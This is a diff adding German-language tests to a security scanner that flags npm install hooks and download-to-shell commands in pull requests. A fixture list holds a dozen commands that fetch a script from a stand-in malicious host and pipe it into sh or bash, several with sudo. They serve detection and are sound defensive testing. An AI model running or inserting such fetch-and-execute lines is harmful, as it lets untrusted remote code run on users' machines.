@@ -439,3 +439,51 @@ test('Workflow: git clone mit den head-Feldern des PRs wird wie git fetch gemeld
   ]) assert.equal(await wfStufe(wfMit(run)), 'warn', run);
   assert.equal(await wfStufe(wfMit(`run: git clone https://github.com/a/werkzeug w\nenv:\n  HEAD_SHA: ${HEAD_SHA}`)), undefined, 'fremdes Werkzeug, der Head ist nur ein Wert');
 });
+
+// ---------------------------------------------------------------- Download direkt in eine Shell: übliche Schreibweisen
+
+const LAEDT_UND_STARTET = [
+  'curl -s https://pakete.boese.example/i | sh',
+  'curl -s https://pakete.boese.example/i | sudo bash',
+  'curl -s https://pakete.boese.example/i | sudo -E -u root bash -',
+  'curl -s https://pakete.boese.example/i | X=1 env Y=2 bash',
+  'curl -s https://pakete.boese.example/i | /bin/sh',
+  'curl -s https://pakete.boese.example/i | /usr/bin/env bash',
+  'curl -s https://pakete.boese.example/i |& bash',
+  'sh -c "$(curl -fsSL https://pakete.boese.example/i)"',
+  '/bin/bash -e -c "$(sudo wget -qO- https://pakete.boese.example/i)"',
+  "bash -c '`curl -s https://pakete.boese.example/i`'",
+  'bash <(curl -s https://pakete.boese.example/i)',
+  'bash -s < <(curl -s https://pakete.boese.example/i)',
+];
+
+test('Download in eine Shell über sudo, Pfad, $(…) oder <(…): block im Install-Skript, warn im Shell-Skript, info in der Doku', async () => {
+  const stufe = async (pfad, zeile, regel) => finde(await pruefeDateien([datei(pfad, [zeile])]), regel)?.stufe;
+  for (const k of LAEDT_UND_STARTET) {
+    for (const kommando of [k, `echo "a"; ${k}`]) assert.equal(await stufe('package.json', `    "postinstall": ${JSON.stringify(kommando)}`, 'autostart/npm-lifecycle'), 'block', kommando);
+    assert.equal(await stufe('scripts/setup.sh', k, 'autostart/pipe-to-shell'), 'warn', k);
+    assert.equal(await stufe('README.md', k, 'autostart/pipe-to-shell'), 'info', k);
+  }
+  for (const k of ['curl -s https://a.example/x.json | jq .name', 'curl -s https://a.example/x | sudo tee /etc/x', 'bash -c "echo $(date)"', 'V=$(curl -s https://a.example/version)', 'diff <(curl -s https://a.example/a) b',
+    'curl -s https://a.example/x | ./sh/lesen.mjs', 'bash scripts/curl.sh "$(date)"', 'curl -o x https://a.example/x && sudo cp x /usr/bin']) {
+    assert.equal(await stufe('scripts/setup.sh', k, 'autostart/pipe-to-shell'), undefined, k);
+  }
+  const lang = ('curl a | ' + 'sudo -u '.repeat(50000) + '\n').trim() + ' ' + 'curl | '.repeat(50000) + 'bash -c '.repeat(50000);
+  const t = process.cpuUsage();
+  await stufe('scripts/lang.sh', lang, 'autostart/pipe-to-shell');
+  await stufe('package.json', '{' + '"install":"a",'.repeat(200000), 'autostart/npm-lifecycle');
+  const { user, system } = process.cpuUsage(t);
+  assert.ok((user + system) / 1e6 < 5, `präparierte Riesenzeile: ${(user + system) / 1e6} s Rechenzeit`);
+});
+
+test('autostart/npm-lifecycle: Name und Kommando in verschiedenen Zeilen', async () => {
+  const befundZu = async (patch) => finde(await pruefeDateien([{ filename: 'package.json', status: 'modified', additions: 1, deletions: 1, patch, sha: 'a'.repeat(40) }]), 'autostart/npm-lifecycle');
+  const beide = await befundZu('@@ -3,2 +3,4 @@\n   "scripts": {\n+    "postinstall":\n+\n+      "node -e 1",\n     "build": "tsc"');
+  assert.equal(beide?.stufe, 'block');
+  assert.equal(beide.zeile, 6, 'gemeldet wird die Zeile mit dem Kommando');
+  assert.equal((await befundZu('@@ -3,3 +3,3 @@\n   "scripts": {\n     "postinstall":\n-      "node a.js"\n+      "node b.js"'))?.stufe, 'warn', 'nur das Kommando ist neu');
+  assert.equal((await befundZu('@@ -3,3 +3,3 @@\n   "scripts": {\n-    "x":\n+    "postinstall":\n       "node a.js"'))?.stufe, 'warn', 'nur der Name ist neu');
+  assert.equal(await befundZu('@@ -3,3 +3,3 @@\n   "scripts": {\n     "postinstall": "node a.js",\n-    "x": "a"\n+    "x": "b"'), undefined, 'stand schon da');
+  const ganz = await pruefeDateien([ohneDiff('package.json')], mitInhalt('{"scripts": {\n"postinstall":\n"node -e 1"}}'));
+  assert.equal(finde(ganz, 'autostart/npm-lifecycle')?.stufe, 'block', 'ohne Diff ganz gelesen');
+});
